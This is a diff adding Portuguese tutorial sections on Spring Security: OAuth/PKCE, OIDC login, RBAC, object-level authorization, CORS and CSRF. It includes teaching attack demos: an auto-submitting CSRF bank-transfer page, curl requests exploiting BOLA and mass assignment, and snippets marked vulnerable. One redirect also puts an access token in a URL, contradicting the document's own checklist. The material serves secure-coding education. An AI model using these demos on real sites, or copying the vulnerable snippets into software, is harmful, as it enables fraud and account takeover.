+    return builder.baseUrl("https://relatorios.interno").requestInterceptor(interceptor).build();
+}
+```
+
+#### PKCE na mão (para entender o que a biblioteca faz)
+
+```java
+// 1) no início do fluxo, o cliente gera:
+byte[] bytes = new byte[32];
+new SecureRandom().nextBytes(bytes);
+String codeVerifier = Base64.getUrlEncoder().withoutPadding().encodeToString(bytes);
+
+String codeChallenge = Base64.getUrlEncoder().withoutPadding().encodeToString(
+    MessageDigest.getInstance("SHA-256").digest(codeVerifier.getBytes(StandardCharsets.US_ASCII)));
+```
+
+```text
+# 2) redirecionamento ao servidor de autorização
+GET /authorize
+  ?response_type=code
+  &client_id=loja-web
+  &redirect_uri=https://app.loja.com/callback      ← cadastrada, exata, sem curinga
+  &scope=openid%20profile%20email
+  &state=aG9qZS1lLXVtLWRpYS1ib20                   ← aleatório, conferido na volta
+  &code_challenge=E9Melhoa2OwvFrEMTJguCHaoeK1t8URWbuGJSstw-cM
+  &code_challenge_method=S256
+```
+
+```bash
+# 3) troca do código pelo token (o code_verifier prova que é o mesmo cliente)
+curl -X POST https://auth.loja.com/token \
+  -d grant_type=authorization_code \
+  -d code=$CODE \
+  -d redirect_uri=https://app.loja.com/callback \
+  -d client_id=loja-web \
+  -d code_verifier=$CODE_VERIFIER
+```
+
+#### Resource Server com scopes
+
+```yaml
+spring:
+  security:
+    oauth2:
+      resourceserver:
+        jwt:
+          issuer-uri: http://localhost:8081/realms/loja
+```
+
+```java
+http.authorizeHttpRequests(a -> a
+    .requestMatchers(HttpMethod.GET,    "/api/pedidos/**").hasAuthority("SCOPE_pedidos:ler")
+    .requestMatchers(HttpMethod.POST,   "/api/pedidos/**").hasAuthority("SCOPE_pedidos:escrever")
+    .requestMatchers(HttpMethod.DELETE, "/api/pedidos/**").hasAuthority("SCOPE_pedidos:admin")
+    .anyRequest().authenticated())
+  .oauth2ResourceServer(o -> o.jwt(Customizer.withDefaults()));
+```
+
+```java
+// convertendo as roles do Keycloak (realm_access.roles) em authorities
+@Bean
+JwtAuthenticationConverter keycloakConverter() {
+    var conversor = new JwtAuthenticationConverter();
+    conversor.setJwtGrantedAuthoritiesConverter(jwt -> {
+        var escopos = new JwtGrantedAuthoritiesConverter().convert(jwt);           // SCOPE_*
+        Map<String, Object> realm = jwt.getClaim("realm_access");
+        List<String> roles = realm == null ? List.of() : (List<String>) realm.getOrDefault("roles", List.of());
+        var todas = new ArrayList<GrantedAuthority>(escopos);
+        roles.forEach(r -> todas.add(new SimpleGrantedAuthority("ROLE_" + r.toUpperCase())));
+        return todas;
+    });
+    return conversor;
+}
+```
+
+#### Login social como *client*
+
+```yaml
+spring:
+  security:
+    oauth2:
+      client:
+        registration:
+          github:
+            client-id: ${GITHUB_CLIENT_ID}
+            client-secret: ${GITHUB_CLIENT_SECRET}
+            scope: read:user, user:email
+            redirect-uri: "{baseUrl}/login/oauth2/code/{registrationId}"
+```
+
+```java
+@Bean
+SecurityFilterChain web(HttpSecurity http) throws Exception {
+    http.authorizeHttpRequests(a -> a.requestMatchers("/", "/erro").permitAll().anyRequest().authenticated())
+        .oauth2Login(o -> o
+            .loginPage("/login")
+            .defaultSuccessUrl("/painel", true)
+            .failureUrl("/login?erro"));
+    return http.build();
+}
+```
+
+```java
+@GetMapping("/api/eu")
+Map<String, Object> eu(@AuthenticationPrincipal OAuth2User user) {
+    return Map.of("login", user.getAttribute("login"), "nome", user.getAttribute("name"));
+}
+```
+
+#### Chamando outra API em nome do usuário
+
+```java
+@GetMapping("/api/meus-repos")
+List<Map<String, Object>> repos(@RegisteredOAuth2AuthorizedClient("github") OAuth2AuthorizedClient cliente) {
+    return RestClient.create()
+        .get().uri("https://api.github.com/user/repos")
+        .header(HttpHeaders.AUTHORIZATION, "Bearer " + cliente.getAccessToken().getTokenValue())
+        .retrieve()
+        .body(new ParameterizedTypeReference<>() {});
+}
+```
+
+#### Checklist de revisão de um fluxo OAuth 2.0
+
+```text
+[ ] Fluxo é Authorization Code + PKCE (nunca Implicit nem Password)
+[ ] redirect_uri cadastrada, exata, https, sem curinga
+[ ] state gerado por requisição e conferido na volta
+[ ] client_secret só em cliente confidencial (servidor), nunca em SPA/mobile
+[ ] scopes mínimos e específicos por operação
+[ ] a API valida iss, aud, exp e o scope exigido
+[ ] access token curto; refresh com rotação
+[ ] token nunca aparece em URL, log ou mensagem de erro
+```
+
+---
 
 ### Erros comuns
 
@@ -1110,6 +2136,201 @@ O **Single Sign-On** é a consequência natural: o usuário autentica **uma vez*
 | Serviço chamando serviço | OAuth2 *Client Credentials* |
 | API recebendo tokens de um provedor | *Resource Server* (JWT/JWKS) |
 
+### Mais exemplos na prática
+
+#### Lendo a configuração de descoberta
+
+```bash
+curl -s https://accounts.google.com/.well-known/openid-configuration | jq '{
+  issuer, authorization_endpoint, token_endpoint, userinfo_endpoint, jwks_uri,
+  scopes_supported, id_token_signing_alg_values_supported }'
+```
+
+```json
+{
+  "issuer": "https://accounts.google.com",
+  "authorization_endpoint": "https://accounts.google.com/o/oauth2/v2/auth",
+  "token_endpoint": "https://oauth2.googleapis.com/token",
+  "userinfo_endpoint": "https://openidconnect.googleapis.com/v1/userinfo",
+  "jwks_uri": "https://www.googleapis.com/oauth2/v3/certs",
+  "scopes_supported": ["openid", "email", "profile"]
+}
+```
+
+É esse documento que permite ao Spring configurar tudo a partir de uma única propriedade `issuer-uri`.
+
+#### Vários provedores ao mesmo tempo
+
+```yaml
+spring:
+  security:
+    oauth2:
+      client:
+        registration:
+          google:
+            client-id: ${GOOGLE_CLIENT_ID}
+            client-secret: ${GOOGLE_CLIENT_SECRET}
+            scope: openid, profile, email
+          github:
+            client-id: ${GITHUB_CLIENT_ID}
+            client-secret: ${GITHUB_CLIENT_SECRET}
+            scope: read:user, user:email
+          keycloak:
+            client-id: loja-web
+            client-secret: ${KC_SECRET}
+            scope: openid, profile, email
+            authorization-grant-type: authorization_code
+        provider:
+          keycloak:
+            issuer-uri: http://localhost:8081/realms/loja
+```
+
+```html
+<!-- links gerados pelo Spring -->
+<a href="/oauth2/authorization/google">Entrar com Google</a>
+<a href="/oauth2/authorization/github">Entrar com GitHub</a>
+<a href="/oauth2/authorization/keycloak">Entrar com a conta corporativa</a>
+```
+
+#### Vinculando a conta externa ao usuário local
+
+```java
+@Entity
+@Table(name = "identidade_externa",
+       uniqueConstraints = @UniqueConstraint(columnNames = {"provedor", "sub"}))
+class IdentidadeExterna {
+    @Id @GeneratedValue Long id;
+    @ManyToOne(fetch = FetchType.LAZY) Usuario usuario;
+    String provedor;          // "google", "github", "keycloak"
+    String sub;               // identificador estável NAQUELE provedor
+    Instant vinculadoEm;
+}
+```
+
+```java
+@Service
+class OidcVinculoService extends OidcUserService {
+
+    private final UsuarioRepository usuarios;
+    private final IdentidadeExternaRepository identidades;
+
+    @Override
+    @Transactional
+    public OidcUser loadUser(OidcUserRequest req) {
+        OidcUser oidc = super.loadUser(req);
+        String provedor = req.getClientRegistration().getRegistrationId();
+        String sub = oidc.getSubject();
+
+        Usuario usuario = identidades.findByProvedorAndSub(provedor, sub)
+            .map(IdentidadeExterna::getUsuario)
+            .orElseGet(() -> vincularOuCriar(provedor, sub, oidc));
+
+        if (!usuario.isAtivo()) throw new DisabledException("conta desativada");
+
+        return new DefaultOidcUser(authoritiesDe(usuario), oidc.getIdToken(), oidc.getUserInfo(), "sub");
+    }
+
+    private Usuario vincularOuCriar(String provedor, String sub, OidcUser oidc) {
+        String email = oidc.getEmail();
+        boolean verificado = Boolean.TRUE.equals(oidc.getEmailVerified());
+
+        Usuario usuario = (verificado ? usuarios.findByEmailIgnoreCase(email) : Optional.<Usuario>empty())
+            .orElseGet(() -> usuarios.save(Usuario.externo(email, oidc.getFullName())));
+
+        identidades.save(new IdentidadeExterna(usuario, provedor, sub));
+        return usuario;
+    }
+}
+```
+
+> A linha `verificado ? … : Optional.empty()` é o ponto de segurança: **sem `email_verified`, nunca vincule a uma conta existente**. Caso contrário, qualquer pessoa cria uma conta no provedor com o e-mail da vítima e assume a conta local.
+
+#### Trocando o login social por um JWT próprio
+
+Padrão comum em SPA: o usuário entra pelo Google, e a sua API devolve **o seu** token.
+
+```java
+@Component
+class SucessoOidcHandler implements AuthenticationSuccessHandler {
+
+    private final TokenService tokens;
+
+    @Override
+    public void onAuthenticationSuccess(HttpServletRequest req, HttpServletResponse res,
+                                        Authentication auth) throws IOException {
+        var usuario = carregarLocal(auth);
+        var par = tokens.emitirPar(usuario, null);
+
+        ResponseCookie refresh = ResponseCookie.from("refresh", par.refreshToken())
+            .httpOnly(true).secure(true).sameSite("Strict").path("/api/auth/refresh").build();
+        res.addHeader(HttpHeaders.SET_COOKIE, refresh.toString());
+
+        res.sendRedirect("https://app.loja.com/login/ok#access=" + par.accessToken());
+    }
+}
+```
+
+```java
+http.oauth2Login(o -> o.successHandler(sucessoOidcHandler));
+```
+
+#### Logout que também encerra a sessão no provedor
+
+```java
+@Bean
+LogoutSuccessHandler oidcLogout(ClientRegistrationRepository registros) {
+    var handler = new OidcClientInitiatedLogoutSuccessHandler(registros);
+    handler.setPostLogoutRedirectUri("{baseUrl}/");
+    return handler;
+}
+
+@Bean
+SecurityFilterChain web(HttpSecurity http, LogoutSuccessHandler oidcLogout) throws Exception {
+    http.logout(l -> l.logoutSuccessHandler(oidcLogout));
+    return http.build();
+}
+```
+
+#### Lendo e validando um ID token manualmente
+
+```java
+@Service
+class IdTokenService {
+
+    Jwt validar(String idToken, String issuer, String clientId, String nonceEsperado) {
+        JwtDecoder decoder = JwtDecoders.fromIssuerLocation(issuer);     // busca o JWKS
+        Jwt jwt = decoder.decode(idToken);
+
+        if (!jwt.getAudience().contains(clientId)) throw new BadCredentialsException("aud inválido");
+        if (!issuer.equals(jwt.getIssuer().toString())) throw new BadCredentialsException("iss inválido");
+        if (!Objects.equals(nonceEsperado, jwt.getClaimAsString("nonce")))
+            throw new BadCredentialsException("nonce inválido (possível replay)");
+        return jwt;
+    }
+}
+```
+
+#### Mapa de decisão
+
+```text
+Tenho usuários próprios, um sistema só
+   → login local + JWT próprio (tópicos 2 a 4)
+
+Quero "Entrar com Google/GitHub"
+   → OIDC como OAuth2 Client (este tópico)
+
+Tenho 5 aplicações internas e quero um login só
+   → provedor central (Keycloak/Entra/Okta) + cada app como Client ou Resource Server
+
+Serviço A chama o serviço B, sem usuário
+   → OAuth2 Client Credentials (tópico 5)
+
+Minha API recebe tokens de um provedor
+   → Resource Server com issuer-uri (JWKS)
+```
+
+---
+
 ### Erros comuns
 
 - Usar o ID token para chamar APIs.
@@ -1237,6 +2458,200 @@ RBAC responde "**que tipo** de usuário pode **que tipo** de operação". Ele **
 - "Só em **horário comercial**" ou "só de dentro da rede da empresa" (contexto).
 
 Para isso existem o **controle por posse** e o **ABAC** (*Attribute-Based Access Control*), no próximo tópico.
+
+### Mais exemplos na prática
+
+#### Migration do modelo de papéis e permissões
+
+```sql
+-- V20__rbac.sql
+create table papel (
+  id   bigint generated always as identity primary key,
+  nome varchar(40) not null,
+  descricao varchar(160),
+  constraint uk_papel_nome unique (nome)
+);
+
+create table permissao (
+  id   bigint generated always as identity primary key,
+  nome varchar(60) not null,                       -- recurso:acao
+  constraint uk_permissao_nome unique (nome)
+);
+
+create table papel_permissao (
+  papel_id     bigint not null references papel(id) on delete cascade,
+  permissao_id bigint not null references permissao(id) on delete cascade,
+  primary key (papel_id, permissao_id)
+);
+
+create table usuario_papel (
+  usuario_id bigint not null references usuario(id) on delete cascade,
+  papel_id   bigint not null references papel(id),
+  primary key (usuario_id, papel_id)
+);
+
+insert into papel (nome, descricao) values
+  ('ADMIN','Acesso total'), ('GERENTE','Gestão de pedidos'), ('USER','Cliente');
+
+insert into permissao (nome) values
+  ('pedido:ler'), ('pedido:criar'), ('pedido:cancelar'),
+  ('produto:ler'), ('produto:escrever'),
+  ('usuario:ler'), ('usuario:escrever'), ('relatorio:ver');
+
+insert into papel_permissao (papel_id, permissao_id)
+select p.id, pe.id from papel p, permissao pe where p.nome = 'ADMIN';
+
+insert into papel_permissao (papel_id, permissao_id)
+select p.id, pe.id from papel p join permissao pe on pe.nome in
+  ('pedido:ler','pedido:criar','pedido:cancelar','produto:ler','relatorio:ver')
+where p.nome = 'GERENTE';
+
+insert into papel_permissao (papel_id, permissao_id)
+select p.id, pe.id from papel p join permissao pe on pe.nome in ('pedido:ler','pedido:criar','produto:ler')
+where p.nome = 'USER';
+```
+
+#### Matriz de permissões (documente a sua)
+
+| Operação | USER | GERENTE | ADMIN |
+| --- | --- | --- | --- |
+| Ver o próprio pedido | ✓ | ✓ | ✓ |
+| Ver pedido de qualquer um | ✗ | ✓ | ✓ |
+| Criar pedido | ✓ | ✓ | ✓ |
+| Cancelar pedido | Só o próprio, em 24 h | ✓ | ✓ |
+| Cadastrar produto | ✗ | ✗ | ✓ |
+| Ver relatórios | ✗ | ✓ | ✓ |
+| Gerenciar usuários | ✗ | ✗ | ✓ |
+
+Essa tabela é o que você traduz em código — e o que o revisor confere.
+
+#### Papéis no token e no `authorizeHttpRequests`
+
+```java
+@Bean
+JwtAuthenticationConverter conversor() {
+    var authorities = new JwtGrantedAuthoritiesConverter();
+    authorities.setAuthoritiesClaimName("roles");
+    authorities.setAuthorityPrefix("ROLE_");
+
+    var conversor = new JwtAuthenticationConverter();
+    conversor.setJwtGrantedAuthoritiesConverter(jwt -> {
+        var lista = new ArrayList<GrantedAuthority>(authorities.convert(jwt));
+        List<String> perms = jwt.getClaimAsStringList("perms");
+        if (perms != null) perms.forEach(p -> lista.add(new SimpleGrantedAuthority(p)));
+        return lista;                                   // ROLE_* e permissões finas juntas
+    });
+    return conversor;
+}
+```
+
+```java
+http.authorizeHttpRequests(a -> a
+    .requestMatchers("/api/auth/**").permitAll()
+    .requestMatchers(HttpMethod.GET,    "/api/produtos/**").hasAuthority("produto:ler")
+    .requestMatchers(HttpMethod.POST,   "/api/produtos/**").hasAuthority("produto:escrever")
+    .requestMatchers(HttpMethod.PUT,    "/api/produtos/**").hasAuthority("produto:escrever")
+    .requestMatchers(HttpMethod.DELETE, "/api/produtos/**").hasRole("ADMIN")
+    .requestMatchers("/api/relatorios/**").hasAnyRole("GERENTE", "ADMIN")
+    .requestMatchers("/api/admin/**").hasRole("ADMIN")
+    .anyRequest().authenticated());
+```
+
+> O token tem tamanho: colocar **200 permissões** em cada requisição é caro. Um meio-termo comum é levar só os papéis no token e resolver as permissões no servidor, com cache (Fase 5, tópico 15).
+
+#### Hierarquia de papéis
+
+```java
+@Bean
+static RoleHierarchy roleHierarchy() {
+    return RoleHierarchyImpl.fromHierarchy("""
+        ROLE_ADMIN > ROLE_GERENTE
+        ROLE_GERENTE > ROLE_USER
+        """);
+}
+
+@Bean
+static MethodSecurityExpressionHandler methodSecurityExpressionHandler(RoleHierarchy hierarquia) {
+    var handler = new DefaultMethodSecurityExpressionHandler();
+    handler.setRoleHierarchy(hierarquia);              // faz @PreAuthorize respeitar a hierarquia
+    return handler;
+}
+```
+
+```java
+@Test void adminHerdaPermissoesDeUser() throws Exception {
+    mvc.perform(get("/api/pedidos").with(jwt().authorities(new SimpleGrantedAuthority("ROLE_ADMIN"))))
+       .andExpect(status().isOk());      // mesmo que a rota exija ROLE_USER
+}
+```
+
+#### Administração de papéis (só para admin, e auditada)
+
+```java
+@RestController
+@RequestMapping("/api/admin/usuarios")
+@PreAuthorize("hasRole('ADMIN')")                      // vale para todos os métodos da classe
+class AdminUsuarioController {
+
+    @GetMapping
+    Page<UsuarioResumo> listar(@PageableDefault Pageable p) { return service.listar(p); }
+
+    @PatchMapping("/{id}/papeis")
+    UsuarioResumo definirPapeis(@PathVariable Long id, @Valid @RequestBody PapeisRequest req,
+                                @AuthenticationPrincipal UsuarioAutenticado quemFez) {
+        return service.definirPapeis(id, req.papeis(), quemFez.getId());
+    }
+
+    @PatchMapping("/{id}/ativo")
+    UsuarioResumo ativar(@PathVariable Long id, @RequestBody AtivoRequest req) {
+        return service.definirAtivo(id, req.ativo());
+    }
+}
+```
+
+```java
+@Transactional
+public UsuarioResumo definirPapeis(Long alvoId, Set<String> nomes, Long autorId) {
+    if (alvoId.equals(autorId) && !nomes.contains("ADMIN")) {
+        throw new RegraDeNegocio("Você não pode remover o próprio papel de administrador");
+    }
+    Usuario alvo = repo.findById(alvoId).orElseThrow();
+    Set<Papel> novos = papeis.findByNomeIn(nomes);
+    if (novos.size() != nomes.size()) throw new RegraDeNegocio("Papel inexistente");
+
+    auditoria.registrar("PAPEIS_ALTERADOS", autorId,
+        Map.of("alvo", alvoId, "de", alvo.nomesDosPapeis(), "para", nomes));
+
+    alvo.definirPapeis(novos);
+    alvo.incrementarTokenVersion();          // o token antigo ainda carrega os papéis antigos!
+    return UsuarioResumo.de(alvo);
+}
+```
+
+#### RBAC × ABAC
+
+```java
+// RBAC: depende do papel
+@PreAuthorize("hasRole('GERENTE')")
+void aprovar(Long pedidoId) { }
+
+// ABAC: depende de atributos (valor, horário, departamento, dono)
+@PreAuthorize("""
+    hasRole('GERENTE')
+    and #valor <= @limites.deAprovacaoPara(authentication.name)
+    and @calendario.emHorarioComercial()
+    """)
+void aprovarComLimite(Long pedidoId, BigDecimal valor) { }
+```
+
+```java
+@Component("limites")
+class LimitesDeAprovacao {
+    BigDecimal deAprovacaoPara(String login) { /* consulta cacheada */ return new BigDecimal("10000"); }
+}
+```
+
+---
 
 ### Erros comuns
 
@@ -1432,6 +2847,224 @@ class PedidoControllerSecurityTest {
 }
 ```
 
+### Mais exemplos na prática
+
+#### Reproduzindo o BOLA (e corrigindo)
+
+```java
+// VULNERÁVEL: autentica, mas não verifica de quem é o pedido
+@GetMapping("/api/pedidos/{id}")
+PedidoDto buscar(@PathVariable Long id) {
+    return PedidoDto.de(repo.findById(id).orElseThrow());
+}
+```
+
+```bash
+# usuário A, autenticado, lê o pedido do usuário B só trocando o número
+curl -H "Authorization: Bearer $TOKEN_A" localhost:8080/api/pedidos/1   # seu    → 200
+curl -H "Authorization: Bearer $TOKEN_A" localhost:8080/api/pedidos/2   # do B   → 200 (falha!)
+```
+
+```java
+// CORRETO: o dono entra na CONSULTA
+@GetMapping("/api/pedidos/{id}")
+PedidoDto buscar(@PathVariable Long id, @AuthenticationPrincipal UsuarioAutenticado u) {
+    return repo.findByIdAndClienteId(id, u.getId())
+        .map(PedidoDto::de)
+        .orElseThrow(() -> new RecursoNaoEncontrado("pedido", id));     // 404, não 403
+}
+```
+
+```java
+interface PedidoRepository extends JpaRepository<Pedido, Long> {
+    Optional<Pedido> findByIdAndClienteId(Long id, Long clienteId);
+    Page<Pedido> findByClienteId(Long clienteId, Pageable pageable);
+    boolean existsByIdAndClienteId(Long id, Long clienteId);
+}
+```
+
+#### Bean de autorização reutilizável
+
+```java
+@Component("pedidoAuth")
+class PedidoAuthorization {
+
+    private final PedidoRepository repo;
+    PedidoAuthorization(PedidoRepository repo) { this.repo = repo; }
+
+    public boolean ehDono(Long pedidoId, Authentication auth) {
+        if (!(auth.getPrincipal() instanceof UsuarioAutenticado u)) return false;
+        return repo.existsByIdAndClienteId(pedidoId, u.getId());
+    }
+
+    public boolean podeCancelar(Long pedidoId, Authentication auth) {
+        return repo.findById(pedidoId)
+            .filter(p -> p.getStatus() == StatusPedido.PENDENTE)
+            .filter(p -> p.getCriadoEm().isAfter(Instant.now().minus(Duration.ofHours(24))))
+            .map(p -> ehDono(pedidoId, auth))
+            .orElse(false);
+    }
+}
+```
+
+```java
+@Service
+class PedidoService {
+
+    @PreAuthorize("hasRole('ADMIN') or @pedidoAuth.ehDono(#id, authentication)")
+    public PedidoDto detalhar(Long id) { /* … */ }
+
+    @PreAuthorize("hasRole('GERENTE') or @pedidoAuth.podeCancelar(#id, authentication)")
+    public void cancelar(Long id) { /* … */ }
+
+    @PostAuthorize("returnObject.clienteId == principal.id or hasRole('ADMIN')")
+    public PedidoDto porCodigo(String codigo) { /* … */ }
+}
+```
+
+#### `AuthorizationManager`: regra complexa fora da expressão
+
+```java
+@Component
+class PedidoAuthorizationManager implements AuthorizationManager<RequestAuthorizationContext> {
+
+    private final PedidoRepository repo;
+
+    @Override
+    public AuthorizationDecision check(Supplier<Authentication> auth, RequestAuthorizationContext ctx) {
+        Authentication a = auth.get();
+        if (a == null || !a.isAuthenticated()) return new AuthorizationDecision(false);
+        if (temPapel(a, "ROLE_ADMIN")) return new AuthorizationDecision(true);
+
+        Long id = Long.valueOf(ctx.getVariables().get("id"));
+        Long usuarioId = ((UsuarioAutenticado) a.getPrincipal()).getId();
+        return new AuthorizationDecision(repo.existsByIdAndClienteId(id, usuarioId));
+    }
+}
+```
+
+```java
+http.authorizeHttpRequests(a -> a
+    .requestMatchers("/api/pedidos/{id}/**").access(pedidoAuthorizationManager)
+    .anyRequest().authenticated());
+```
+
+#### Evitando mass assignment
+
+```java
+// VULNERÁVEL: o JSON pode trazer campos que o cliente não deveria controlar
+@PostMapping("/api/usuarios")
+Usuario criar(@RequestBody Usuario u) { return repo.save(u); }
+```
+
+```bash
+curl -X POST localhost:8080/api/usuarios -H 'Content-Type: application/json' \
+  -d '{"email":"x@x.com","senhaHash":"...","papeis":[{"nome":"ADMIN"}],"ativo":true}'
+```
+
+```java
+// CORRETO: DTO fechado, papel definido pelo servidor
+public record CriarUsuarioRequest(@NotBlank @Email String email,
+                                  @NotBlank @Size(min = 12, max = 64) String senha,
+                                  @NotBlank String nome) {}
+```
+
+```yaml
+spring:
+  jackson:
+    deserialization:
+      fail-on-unknown-properties: true      # recusa campos inesperados em vez de ignorar
+```
+
+#### Autorização em nível de campo
+
+```java
+// em vez de esconder campo com anotação, devolva DTOs diferentes
+@GetMapping("/api/funcionarios/{id}")
+Object detalhar(@PathVariable Long id, Authentication auth) {
+    Funcionario f = service.porId(id);
+    boolean rh = auth.getAuthorities().stream()
+        .anyMatch(a -> a.getAuthority().equals("ROLE_RH") || a.getAuthority().equals("ROLE_ADMIN"));
+    return rh ? FuncionarioRh.de(f) : FuncionarioPublico.de(f);
+}
+```
+
+```java
+// filtrando coleção (cuidado com o custo em listas grandes)
+@PostFilter("filterObject.clienteId == principal.id or hasRole('ADMIN')")
+List<PedidoDto> listarTudo() { /* … */ }
+```
+
+Para listas, **filtrar na consulta** é sempre melhor do que filtrar depois:
+
+```java
+Page<PedidoDto> meus(@AuthenticationPrincipal UsuarioAutenticado u, Pageable p) {
+    return repo.findByClienteId(u.getId(), p).map(PedidoDto::de);
+}
+```
+
+#### Multi-tenant: o filtro que não pode faltar
+
+```java
+@Entity
+@FilterDef(name = "tenantFilter", parameters = @ParamDef(name = "tenantId", type = Long.class))
+@Filter(name = "tenantFilter", condition = "tenant_id = :tenantId")
+class Pedido { @Column(name = "tenant_id", nullable = false, updatable = false) Long tenantId; }
+```
+
+```java
+@Component
+class TenantAspect {
+    @PersistenceContext private EntityManager em;
+
+    @Before("@annotation(org.springframework.transaction.annotation.Transactional)")
+    void ativarFiltro() {
+        Long tenant = TenantContext.atual();
+        em.unwrap(Session.class).enableFilter("tenantFilter").setParameter("tenantId", tenant);
+    }
+}
+```
+
+#### Testes que provam as negativas
+
+```java
+@SpringBootTest
+@AutoConfigureMockMvc
+class AutorizacaoIT {
+
+    @Autowired MockMvc mvc;
+
+    @Test void semTokenDa401() throws Exception {
+        mvc.perform(get("/api/pedidos/1")).andExpect(status().isUnauthorized());
+    }
+
+    @Test void donoLe() throws Exception {
+        mvc.perform(get("/api/pedidos/1").with(jwt().jwt(j -> j.subject("1"))))
+           .andExpect(status().isOk());
+    }
+
+    @Test void naoDonoRecebe404() throws Exception {
+        mvc.perform(get("/api/pedidos/1").with(jwt().jwt(j -> j.subject("2"))))
+           .andExpect(status().isNotFound());             // não revela que o pedido existe
+    }
+
+    @Test void userNaoCadastraProduto() throws Exception {
+        mvc.perform(post("/api/produtos").with(jwt().authorities(new SimpleGrantedAuthority("ROLE_USER")))
+                .contentType(MediaType.APPLICATION_JSON).content("{}"))
+           .andExpect(status().isForbidden());
+    }
+
+    @Test void papelNoCorpoEIgnorado() throws Exception {
+        mvc.perform(post("/api/auth/cadastro").contentType(MediaType.APPLICATION_JSON)
+                .content("""
+                    {"email":"x@x.com","senha":"senha-de-teste-123","nome":"X","papeis":["ADMIN"]}"""))
+           .andExpect(status().isBadRequest());           // campo desconhecido recusado
+    }
+}
+```
+
+---
+
 ### Erros comuns
 
 - Proteger só a rota e **esquecer a posse do dado** (BOLA).
@@ -1611,6 +3244,200 @@ response.addHeader(HttpHeaders.SET_COOKIE, cookie.toString());
 | Protege a API? | **Não** (qualquer cliente fora do navegador ignora) | **Sim**, no cenário de cookies |
 | Erro típico | "blocked by CORS policy" no console | 403 em POST com cookie de sessão |
 
+### Mais exemplos na prática
+
+#### Reproduzindo o erro de CORS
+
+```html
+<!-- página servida em http://localhost:3000 -->
+<script>
+fetch('http://localhost:8080/api/produtos')
+  .then(r => r.json()).then(console.log)
+  .catch(console.error);
+</script>
+```
+
+```text
+Access to fetch at 'http://localhost:8080/api/produtos' from origin 'http://localhost:3000'
+has been blocked by CORS policy: No 'Access-Control-Allow-Origin' header is present
+on the requested resource.
+```
+
+Repare: a requisição **chegou** ao servidor. Quem bloqueou a leitura foi o navegador.
+
+```bash
+# prova de que CORS não protege a API
+curl -s http://localhost:8080/api/produtos        # funciona normalmente: curl ignora CORS
+```
+
+#### Configuração central, por ambiente
+
+```java
+@Configuration
+class CorsConfig {
+
+    @Bean
+    CorsConfigurationSource corsConfigurationSource(CorsProperties props) {
+        var cfg = new CorsConfiguration();
+        cfg.setAllowedOrigins(props.origens());                 // lista EXATA, por perfil
+        cfg.setAllowedMethods(List.of("GET","POST","PUT","PATCH","DELETE","OPTIONS"));
+        cfg.setAllowedHeaders(List.of("Authorization","Content-Type","X-Correlation-Id"));
+        cfg.setExposedHeaders(List.of("Location","X-Total-Count"));
+        cfg.setAllowCredentials(props.credenciais());           // true só se usar cookies
+        cfg.setMaxAge(Duration.ofHours(1));                     // cacheia o preflight
+
+        var source = new UrlBasedCorsConfigurationSource();
+        source.registerCorsConfiguration("/api/**", cfg);
+        return source;
+    }
+}
+```
+
+```java
+@Validated
+@ConfigurationProperties(prefix = "app.cors")
+record CorsProperties(@NotEmpty List<String> origens, boolean credenciais) {}
+```
+
+```yaml
+# application-dev.yml
+app.cors:
+  origens: [ "http://localhost:3000", "http://localhost:5173" ]
+  credenciais: false
+---
+# application-prod.yml
+app.cors:
+  origens: [ "https://app.loja.com", "https://admin.loja.com" ]
+  credenciais: true
+```
+
+```java
+http.cors(Customizer.withDefaults());     // precisa estar NA cadeia, para o preflight passar antes do auth
+```
+
+#### Inspecionando o preflight
+
+```bash
+curl -i -X OPTIONS http://localhost:8080/api/pedidos \
+  -H "Origin: https://app.loja.com" \
+  -H "Access-Control-Request-Method: POST" \
+  -H "Access-Control-Request-Headers: authorization,content-type"
+```
+
+```text
+HTTP/1.1 200
+Access-Control-Allow-Origin: https://app.loja.com
+Access-Control-Allow-Methods: GET,POST,PUT,PATCH,DELETE,OPTIONS
+Access-Control-Allow-Headers: authorization, content-type
+Access-Control-Max-Age: 3600
+Vary: Origin, Access-Control-Request-Method, Access-Control-Request-Headers
+```
+
+```bash
+# origem não permitida
+curl -i -X OPTIONS http://localhost:8080/api/pedidos -H "Origin: https://site-malicioso.com" \
+  -H "Access-Control-Request-Method: POST"
+# HTTP/1.1 403  Invalid CORS request
+```
+
+#### O que **não** fazer em CORS
+
+```java
+cfg.setAllowedOrigins(List.of("*"));
+cfg.setAllowCredentials(true);                 // combinação proibida (e insegura)
+
+cfg.setAllowedOriginPatterns(List.of("*"));    // equivalente a liberar tudo: evite em API autenticada
+
+// pior de todos: refletir a origem recebida
+String origem = request.getHeader("Origin");
+response.setHeader("Access-Control-Allow-Origin", origem);   // qualquer site passa a ter acesso
+```
+
+#### Demonstrando o CSRF
+
+```html
+<!-- site-malicioso.com — a vítima só precisa abrir esta página -->
+<h1>Você ganhou um prêmio!</h1>
+<form id="f" action="https://banco.com/transferir" method="POST">
+  <input type="hidden" name="para" value="conta-do-atacante">
+  <input type="hidden" name="valor" value="5000">
+</form>
+<script>document.getElementById('f').submit();</script>
+```
+
+O navegador envia o cookie de sessão de `banco.com` **automaticamente**. Sem defesa, a transferência acontece.
+
+#### Token CSRF em SPA
+
+```java
+@Bean
+SecurityFilterChain comCookie(HttpSecurity http) throws Exception {
+    http.csrf(csrf -> csrf
+        .csrfTokenRepository(CookieCsrfTokenRepository.withHttpOnlyFalse())   // JS lê XSRF-TOKEN
+        .ignoringRequestMatchers("/api/webhooks/**"));                        // webhook externo assinado
+    return http.build();
+}
+```
+
+```javascript
+// no front: lê o cookie e devolve no cabeçalho
+function csrfToken() {
+  return document.cookie.split('; ').find(c => c.startsWith('XSRF-TOKEN='))?.split('=')[1];
+}
+
+fetch('/api/pedidos', {
+  method: 'POST',
+  credentials: 'include',
+  headers: { 'Content-Type': 'application/json', 'X-XSRF-TOKEN': decodeURIComponent(csrfToken()) },
+  body: JSON.stringify(pedido)
+});
+```
+
+> A integração do CSRF com SPAs tem detalhes de versão (proteção contra BREACH, `CsrfTokenRequestAttributeHandler`, necessidade de um filtro que force a geração do token). Siga a documentação da sua versão do Spring Security.
+
+#### Cookies bem configurados
+
+```java
+ResponseCookie sessao = ResponseCookie.from("SESSION", valor)
+    .httpOnly(true)        // JavaScript não lê → mitiga roubo por XSS
+    .secure(true)          // só em HTTPS
+    .sameSite("Lax")       // "Strict" é mais seguro; "Lax" permite navegação vinda de links
+    .path("/")
+    .maxAge(Duration.ofHours(8))
+    .build();
+```
+
+```yaml
+server:
+  servlet:
+    session:
+      cookie:
+        http-only: true
+        secure: true
+        same-site: lax
+```
+
+| `SameSite` | Comportamento |
